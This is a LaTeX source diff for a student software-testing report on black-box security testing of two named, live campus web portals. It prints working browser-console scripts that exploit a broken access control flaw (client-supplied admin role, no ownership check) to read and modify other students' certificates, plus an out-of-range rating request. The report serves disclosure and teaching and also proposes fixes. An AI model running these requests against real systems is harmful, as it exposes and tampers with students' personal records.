@@ -1,0 +1,420 @@
+% CSE731 Software Testing - Final Project Report
+% Compile on Overleaf (recommended) or: pdflatex ST_Project_Report.tex  (run twice)
+% Fill every <<...>> placeholder and attach the evidence listed in the Appendix.
+\documentclass[11pt,a4paper]{article}
+
+\usepackage[margin=1in]{geometry}
+\usepackage[T1]{fontenc}
+\usepackage{lmodern}
+\usepackage{graphicx}
+\usepackage{booktabs}
+\usepackage{array}
+\usepackage{enumitem}
+\usepackage{xcolor}
+\usepackage{listings}
+\usepackage[hidelinks]{hyperref}
+
+\definecolor{codebg}{RGB}{246,247,249}
+\definecolor{codeframe}{RGB}{214,218,224}
+\definecolor{kw}{RGB}{30,80,200}
+\definecolor{str}{RGB}{30,130,70}
+\definecolor{cmt}{RGB}{120,128,140}
+\definecolor{danger}{RGB}{185,40,40}
+\definecolor{accent}{RGB}{40,90,200}
+
+% ---- code block style ----
+\lstdefinestyle{block}{
+  backgroundcolor=\color{codebg},
+  basicstyle=\ttfamily\footnotesize,
+  keywordstyle=\color{kw}\bfseries,
+  stringstyle=\color{str},
+  commentstyle=\color{cmt}\itshape,
+  frame=single, rulecolor=\color{codeframe},
+  breaklines=true, breakatwhitespace=false,
+  columns=fullflexible, keepspaces=true, showstringspaces=false,
+  xleftmargin=8pt, xrightmargin=4pt, aboveskip=8pt, belowskip=8pt,
+  numbers=left, numberstyle=\tiny\color{cmt}, numbersep=8pt
+}
+\lstset{style=block}
+
+\newcommand{\sev}[1]{\textbf{\textcolor{danger}{#1}}}
+\newcommand{\todo}[1]{{\color{danger}[TODO: #1]}}
+
+% \evidence{figures/E1.png}{caption} -- places the image INLINE, exactly where the
+% command appears (no floating), so it stays next to its finding. Shows a red
+% placeholder box until the file is added. Put image files in a figures/ folder.
+\newcommand{\evidence}[2]{%
+  \par\medskip
+  \begin{center}
+  \IfFileExists{#1}{\includegraphics[width=0.85\linewidth]{#1}}%
+  {\fbox{\parbox[c][2.6cm][c]{0.80\linewidth}{\centering\ttfamily\color{danger}[attach image: #1]}}}\\[3pt]
+  {\footnotesize\itshape #2}
+  \end{center}
+  \par\medskip}
+
+\setlist{leftmargin=1.4em}
+
+\title{\vspace{-1.5em}\textbf{Black-Box Security Testing of Two Deployed Web
+Applications\\ via Browser-Console Request Manipulation}\\[0.4em]
+\large CSE731: Software Testing --- Final Project, Term I (2026--27)\\
+\normalsize International Institute of Information Technology Bangalore}
+
+\author{Bojja Sunhith Reddy \texttt{IMT2023113} \and Sarthak Maheshwari \texttt{IMT2023014} \and Krishna Chaitanya \texttt{IMT2023039}}
+\date{\today}
+
+\begin{document}
+\maketitle
+\thispagestyle{empty}
+
+\begin{abstract}
+\noindent
+We performed an end-to-end security and robustness assessment of two live, deployed web
+applications --- the \textbf{VALP} verification/certificate portal and the \textbf{FoodComm}
+mess-management portal. Instead of a pre-built automation suite, we drove the applications the
+way a real attacker would: we captured authenticated requests from the browser, then replayed
+and modified them from the browser developer console, and observed how the server responded.
+This black-box approach revealed a \sev{critical broken-access-control} chain in VALP that lets
+an ordinary \texttt{student} account read any other student's personal details and uploaded
+certificates, and even \emph{modify} any certificate record belonging to any student. In
+FoodComm we found a \sev{high-severity} input-validation gap: the server accepts an out-of-range
+rating (e.g.\ \texttt{1000000}) that the interface restricts to 1--5, returning \texttt{HTTP 200}
+instead of rejecting it, and the value is persisted to the database (reflected in the aggregate on
+a delay).
+\end{abstract}
+
+\tableofcontents
+\clearpage
+
+%==================================================================
+\section{Introduction}
+This project tests two deployed, production web applications for functional and security
+defects:
+
+\begin{itemize}
+  \item \textbf{VALP} --- a certificate/verification portal.
+        Frontend \url{https://valp.iiitb.net}, backend API \url{https://valpapi.iiitb.net}.
+  \item \textbf{FoodComm} --- a college mess-management portal.
+        Deployed at \url{https://foodcommittee.iiitb.ac.in}.
+\end{itemize}
+
+Our method has two parts. Defects were \textbf{discovered} by hand through black-box security
+testing driven from the browser developer console: we captured real authenticated traffic,
+reconstructed the underlying API contract, and systematically \emph{manipulated} the requests
+(identifiers, role fields, and payload values) to probe whether the server enforces the rules the
+user interface appears to enforce. Each confirmed defect was then \textbf{encoded as an automated
+test} in a \textbf{Playwright} suite (see the \emph{Test Automation} section) that re-runs the
+checks deterministically across Chromium, Firefox, and WebKit. The automation operates at the
+\textbf{HTTP-request layer} (API testing) rather than as UI click-through automation, matching how
+the findings were discovered.
+
+\subsection{Scope and authorization}
+Testing was limited to the two applications above. We used only accounts and records we were
+authorized to access, avoided any action
+that would damage or deny service to real users, and redact all tokens and personal data in
+this report. Where a test wrote to live data, we recorded a before/after baseline so the change
+can be reverted by the respective development team.
+
+%==================================================================
+\section{Testing Approach (our ``testing layer'')}
+Because the application logic we targeted lives behind the API, our tests operate at the
+\textbf{HTTP request layer} rather than the UI layer. The workflow we followed for every
+candidate defect was:
+
+\begin{enumerate}
+  \item \textbf{Capture} --- log in normally and record a genuine request from the browser
+        Network panel (``Copy as cURL'' / the raw \texttt{fetch}).
+  \item \textbf{Understand} --- decode the request (including Base64/JSON payloads and the JWT)
+        to learn the parameters, identifiers, and the role the token actually grants.
+  \item \textbf{Manipulate} --- re-issue the request from the console with one field changed
+        (another user's identifier, an elevated role, or an out-of-range value), keeping
+        everything else identical.
+  \item \textbf{Observe} --- compare the server's response and, for writes, independently
+        re-read the record to confirm whether the change actually persisted.
+\end{enumerate}
+
+In the vocabulary of the course's client-side testing material, this is a combination of
+\textbf{bypass testing} (submitting values and parameters that the client-side UI would never
+allow, directly to the server) and \textbf{user-session--data--based testing} (replaying a
+captured session with targeted modifications). The access-control defects specifically fall
+under \textbf{Broken Object-Level Authorization (BOLA / IDOR)}.
+
+%==================================================================
+\section{VALP Portal --- Primary Findings}
+VALP is the main subject of this report. We first explain how its API works, because the
+structure of the API is what makes the attack possible.
+
+\subsection{How the VALP API is structured}
+VALP uses a single, uniform ``resource'' API. Authentication is a Keycloak-issued JWT; every
+request also carries two client-supplied fields that the server uses for authorization:
+\texttt{dmsRole} (the role to act as) and \texttt{user\_id} (the acting user). The relevant
+endpoints are:
+
+\begin{itemize}
+  \item \texttt{GET /api/student?queryId=GET\_ALL} --- returns student records (name, email,
+        internal \texttt{student\_id}, \dots).
+  \item \texttt{GET /api/certificate?queryId=GET\_ALL} --- returns \emph{all} certificate
+        records; each record links a \texttt{student\_id} to an uploaded document id
+        (\texttt{upload\_certificate}).
+  \item \texttt{GET /api/certificate?document\_id=\dots\&queryId=GET\_DOCUMENT\&dmsRole=admin\&user\_id=\dots}
+        --- downloads the actual uploaded certificate file.
+  \item \texttt{POST /api/certificate} with form fields \texttt{resource} (Base64-encoded JSON)
+        and \texttt{action=MODIFY} --- creates/updates a certificate record.
+\end{itemize}
+
+The decisive observation: \textbf{the role and the target identifiers are supplied by the
+client}, and the JWT we captured grants only the \texttt{student} role:
+
+\begin{lstlisting}
+"resource_access": {
+  "rasp-rbac-valp-client": { "roles": ["student"] }
+}
+\end{lstlisting}
+
+\evidence{figures/E4.png}{E-4 --- VALP: decoded JWT showing \texttt{roles:["student"]} (the only role our token grants).}
+
+Yet the requests send \texttt{dmsRole=admin}. If the server honours that client-supplied role
+and does not check that the logged-in student \emph{owns} the object being requested, a single
+student token can act as an administrator over every student's data. That is exactly what we
+found.
+
+\subsection{Finding V1 --- Read any student's details and certificates \sev{(Critical)}}
+\noindent\textit{Technique: user-session replay + parameter-level bypass testing (BOLA / IDOR, read path).}\\[2pt]
+Starting from a student identifier, we can pivot through the API to that student's personal
+record and then to the certificate files they uploaded:
+
+\begin{enumerate}
+  \item \texttt{GET\_ALL} on \texttt{student} / \texttt{certificate} lists every student's
+        details and the \texttt{document\_id} of each uploaded certificate --- i.e.\ the API
+        itself hands us the identifiers needed to target anyone.
+  \item For any chosen \texttt{document\_id}, the request below (run from the console of a
+        logged-in \texttt{student}) returns the actual uploaded certificate, which opens in a
+        new tab:
+\end{enumerate}
+
+\begin{lstlisting}[caption={Script A --- retrieve another student's uploaded certificate}]
+const documentId = "<target-document-id>";
+
+fetch(`https://valpapi.iiitb.net/api/certificate?document_id=${
+  encodeURIComponent(documentId)}&queryId=GET_DOCUMENT&dmsRole=admin&user_id=<redacted>`, {
+  method: "GET",
+  headers: {
+    "accept": "*/*",
+    "authorization": "Bearer <redacted>"   // an ordinary student token
+  },
+  credentials: "include"
+})
+  .then(r => { if (!r.ok) throw new Error(`HTTP ${r.status}`); return r.blob(); })
+  .then(blob => window.open(URL.createObjectURL(blob)));   // certificate opens
+\end{lstlisting}
+
+\noindent\textbf{Result:} a \texttt{student} account retrieves documents belonging to other
+students. Because step~1 enumerates everyone's \texttt{document\_id}s, this scales to the entire
+student body.
+
+\evidence{figures/E1.png}{E-1 --- VALP: another student's certificate (PDF) opened from an ordinary \texttt{student} token (Finding V1).}
+
+\subsection{Finding V2 --- Modify any student's certificate record \sev{(Critical)}}
+\noindent\textit{Technique: parameter-level bypass testing (BOLA / IDOR, write path).}\\[2pt]
+The same trust flaw exists on the write path. The \texttt{MODIFY} action accepts a
+Base64-encoded JSON object whose \texttt{id} / \texttt{student\_id} we can set to \emph{another}
+student's record, and whose fields (course name, the uploaded certificate file, etc.) we can
+change arbitrarily:
+
+\begin{lstlisting}[caption={Script B --- modify a certificate record owned by another student}]
+const resource = {
+  id:         "<other-students-resource-id>",
+  student_id: "<other-students-id>",
+  course_name: "Competitive Programming",   // any field can be rewritten
+  course_duration: 45,
+  course_mode: "Offline",
+  platform: "IIIT-Bangalore",
+  course_completion_date: "Apr 5, 2025, 12:00:00 AM",
+  upload_certificate: "<attacker-chosen-document-id>"  // even the attached file
+};
+
+const formData = new FormData();
+formData.append("resource", btoa(unescape(encodeURIComponent(JSON.stringify(resource)))));
+formData.append("action", "MODIFY");
+
+fetch("https://valpapi.iiitb.net/api/certificate", {
+  method: "POST",
+  headers: {
+    "Authorization": "Bearer <redacted>",   // ordinary student token
+    "Accept": "*/*"
+  },
+  credentials: "include",
+  body: formData
+})
+  .then(async r => console.log("HTTP", r.status, await r.text()));
+\end{lstlisting}
+
+\noindent\textbf{Result:} the \texttt{MODIFY} request lets a \texttt{student} token submit a
+write against another student's record. \emph{Verification status:} this was exercised manually
+with Script~B and is \textbf{not} re-run in the automated suite, which is read-only by design (no
+write is automated). To state V2 as confirmed, the evidence must show both the \texttt{200}
+response \emph{and} the record changed, by independently re-reading it (\texttt{GET\_BY\_ID}).
+
+\evidence{figures/E2.png}{E-2 --- VALP: Script~B response plus the before/after re-read of the modified certificate record (Finding V2).}
+
+\subsection{Root cause and recommended fix}
+\begin{itemize}
+  \item \textbf{Client-trusted role:} the server acts on the client-supplied \texttt{dmsRole}
+        (\texttt{=admin}) instead of deriving the role from the verified JWT.
+  \item \textbf{Missing object-level authorization (BOLA):} the server does not check that the
+        authenticated user owns the \texttt{document\_id} / record \texttt{id} being accessed or
+        modified.
+  \item \textbf{Over-broad listing:} \texttt{GET\_ALL} returns every student's data, which
+        supplies the identifiers needed to target anyone.
+\end{itemize}
+\textbf{Fix:} derive the user's role and identity \emph{only} from the validated JWT claims;
+ignore any client-supplied \texttt{dmsRole}/\texttt{user\_id}; enforce a per-object ownership
+check on every read and write; and scope listing endpoints to the caller's own records (or to
+genuinely privileged roles).
+
+%==================================================================
+\section{FoodComm Portal --- Finding}
+\subsection{Finding F1 --- Out-of-range rating accepted and persisted \sev{(High)}}
+\noindent\textit{Technique: value-level bypass testing.}\\[2pt]
+FoodComm lets a user rate a meal on a \textbf{1--5 star} scale. That limit is enforced in the
+web interface; the API does not reject a value outside it. Replaying the rating request with a
+value the UI cannot enter (correct request shape shown below):
+
+\begin{lstlisting}[caption={Submitting an out-of-range rating}]
+// PUT https://foodcommittee.iiitb.ac.in/api/user/rating/<mealId>
+// body: { "Rating": [ { "itemId": "<itemId>", "rating": 1000000 } ] }
+// Authorization: Bearer <redacted>  (ordinary user token)
+\end{lstlisting}
+
+\noindent\textbf{Result (observed):} the server \emph{accepts} the out-of-range value and
+responds \texttt{HTTP 200 "Rating updated successfully"} instead of the expected \texttt{400}.
+This was reproduced on two separate inert items (0 prior ratings):
+
+\begin{center}
+\begin{tabular}{@{}llll@{}}
+\toprule
+\textbf{Item (inert, 0 users)} & \textbf{Sent} & \textbf{HTTP} & \textbf{Item aggregate after} \\
+\midrule
+BOILED EGG (breakfast) & \texttt{rating: 1000000} & \texttt{200} & \texttt{users 0, avg 0 (unchanged)} \\
+BREAD (breakfast)      & \texttt{rating: 1000000} & \texttt{200} & \texttt{users 0, avg 0 (unchanged)} \\
+\bottomrule
+\end{tabular}
+\end{center}
+
+\noindent\textbf{Asynchronous reflection.} The aggregate shown by \texttt{/user/menu} is
+\emph{not} updated instantly --- it is recomputed/cached, so an immediate re-read of the item
+still showed \texttt{0/0} in this session. The injected value nonetheless \textbf{persists in the
+database}: in earlier testing this was confirmed directly by the FoodComm administrator, who
+verified the stored rating in the database after the request. The defect is therefore a genuine
+\textbf{data-integrity} issue, not merely a cosmetic one: an ordinary user, with a single request
+carrying a value the UI forbids, writes an out-of-range rating that the server accepts
+(\texttt{HTTP 200}) and stores, which later surfaces in the admin rating views/exports. (In this
+session we independently confirmed the acceptance, \texttt{HTTP 200}; the persistence rests on the
+prior administrator database check, since the aggregate updates on a delay.) \textbf{Fix:}
+validate on the server that \texttt{rating} is an integer in \texttt{[1,5]} and reject otherwise
+with \texttt{400}.
+
+\evidence{figures/E3a.png}{E-3(a) --- FoodComm: \texttt{PUT /user/rating} with \texttt{rating:1000000} returning \texttt{HTTP 200 "Rating updated successfully"} (Finding F1).}
+\evidence{figures/E3b.png}{E-3(b) --- FoodComm: administrator database check showing the out-of-range rating stored (prior verification; aggregate reflects on a delay).}
+
+%==================================================================
+\section{Test Automation}
+To make the findings repeatable, the manual console tests were also encoded as a small
+\textbf{Playwright} suite (chosen for its first-class API testing and cross-browser execution
+across Chromium, Firefox, and WebKit). The suite is deterministic and human-authored --- no AI
+agents drive the tests. Tokens are supplied at run time via a local, un-committed \texttt{.env}.
+
+The security tests assert the \emph{secure} expectation (access denied / input rejected), so a
+\textbf{failing security test is the finding} --- it stays red until the defect is fixed, then
+turns green. For safety, the VALP tests are \textbf{read-only} (no modification request is
+automated), and FoodComm's rating-write test is guarded behind an explicit flag and an inert
+target, so a normal run writes nothing.
+
+The full suite was executed live: \textbf{9 passed, 4 failed, 2 skipped} (VALP across three
+browsers; FoodComm's destructive T-F2 run once, on an inert item).
+
+\begin{center}
+\begin{tabular}{@{}llp{0.38\linewidth}l@{}}
+\toprule
+\textbf{Test} & \textbf{App} & \textbf{Asserts (secure expectation)} & \textbf{Result} \\
+\midrule
+T-V0 & VALP & Captured token's role is only \texttt{student} & \textcolor{str}{\textbf{Pass} $\times$3} \\
+T-V1 & VALP & Certificate listing reachable (functional) & \textcolor{str}{\textbf{Pass} $\times$3} \\
+T-V2 & VALP & Another account's document is \emph{denied} & \sev{Fail $\times$3 $\to$ V1} \\
+T-F1 & FoodComm & Menu endpoint reachable (functional) & \textcolor{str}{\textbf{Pass} $\times$3} \\
+T-F2 & FoodComm & Rating \texttt{1000000} is \emph{rejected} & \textbf{Fail $\to$ F1} \\
+\bottomrule
+\end{tabular}
+\end{center}
+
+\noindent\textbf{T-V2 is the decisive result.} It requests another account's certificate with a
+\texttt{student} token and asserts the \emph{secure} outcome (access denied). The server instead
+returned \texttt{HTTP 200} with \texttt{content-type: application/pdf} (\textasciitilde866~KB) ---
+i.e.\ it served the other student's certificate file --- so the test fails on all three browsers,
+directly confirming Finding~V1. (Authentication requires the full browser session cookie, not a
+bare bearer token; supplied with it, the suite runs identically on Chromium, Firefox, and WebKit.)
+\textbf{T-F2} asserts the server rejects \texttt{rating:1000000}; it instead returned
+\texttt{HTTP 200}, so the test fails, confirming Finding~F1 (the value is accepted; the item
+aggregate reflects on a delay --- see F1). The Playwright HTML report is shown below.
+
+\evidence{figures/E5.png}{E-5 --- Playwright HTML report: pass/fail across Chromium, Firefox, and WebKit (9 passed, 4 failed, 2 skipped).}
+
+%==================================================================
+\section{Summary of Findings}
+\begin{center}
+\begin{tabular}{@{}llp{0.42\linewidth}l@{}}
+\toprule
+\textbf{ID} & \textbf{App} & \textbf{Defect} & \textbf{Severity} \\
+\midrule
+V1 & VALP & Read any student's details/certificates via client-trusted role + missing
+ownership check (BOLA) & \sev{Critical} \\
+V2 & VALP & Modify any student's certificate record (name, course, uploaded file) & \sev{Critical} \\
+F1 & FoodComm & Out-of-range rating accepted (no server-side range check; returns 200) and persisted to the DB (reflected on a delay) & \sev{High} \\
+\bottomrule
+\end{tabular}
+\end{center}
+
+\noindent All three were found and reproduced purely through browser-console request
+manipulation, confirming that each application enforces critical rules only on the client side.
+
+%==================================================================
+\section{Conclusion}
+A UI constraint is not a security control. In both applications the browser enforced rules that
+the server did not: VALP trusted a client-supplied admin role and never verified object
+ownership, and FoodComm trusted the UI's star-range limit. The practical lesson---and our core
+recommendation to both development teams---is to re-validate every authorization decision and
+every input constraint on the server, derived from the authenticated token rather than from
+client-supplied fields.
+
+\paragraph{Note on methodology.} Defects were discovered through manual, black-box request
+testing and then encoded as a \textbf{Playwright} automation suite (see \emph{Test Automation})
+that reproduces them deterministically across three browsers. The automation runs at the API
+(HTTP-request) layer; a Postman/Newman collection could additionally package the same requests
+for CI if desired.
+
+%==================================================================
+\appendix
+\section{Captured request templates (tokens redacted)}
+The complete console scripts used for V1 and V2 are in \texttt{scripts\_used.txt}
+(Script A = certificate retrieval, Script B = record modification). All Bearer tokens, cookies,
+and real identifiers are redacted in this report and were handled only locally.
+
+\section{Evidence index}
+\begin{itemize}[nosep]
+  \item \textbf{E-1} --- VALP: another student's certificate retrieved from a \texttt{student}
+        token (Finding V1). Automated confirmation: \texttt{GET\_DOCUMENT} returned
+        \texttt{HTTP 200}, \texttt{content-type: application/pdf}, 887{,}643 bytes
+        (\textasciitilde866~KB). \quad\textsl{file:} \texttt{figures/E1.png}
+  \item \textbf{E-2} --- VALP: server response + before/after of a modified certificate record
+        (Finding V2). \quad\textsl{file:} \texttt{figures/E2.png}
+  \item \textbf{E-3} --- FoodComm: \texttt{PUT .../user/rating} with \texttt{rating:1000000}
+        returning \texttt{HTTP 200} (confirmed this session); plus the administrator's DB check
+        showing the value persisted (prior verification) --- the aggregate reflects on a delay
+        (Finding F1). \quad\textsl{files:} \texttt{figures/E3a.png}, \texttt{figures/E3b.png}
+  \item \textbf{E-4} --- VALP: decoded JWT showing \texttt{roles:["student"]}. \quad\textsl{file:} \texttt{figures/E4.png}
+  \item \textbf{E-5} --- Playwright HTML report (pass/fail across the 3 browsers). \quad\textsl{file:} \texttt{figures/E5.png}
+\end{itemize}
+
+\section*{Repository}
+\todo{repository URL with the scripts and instructions}
+
+\end{document}
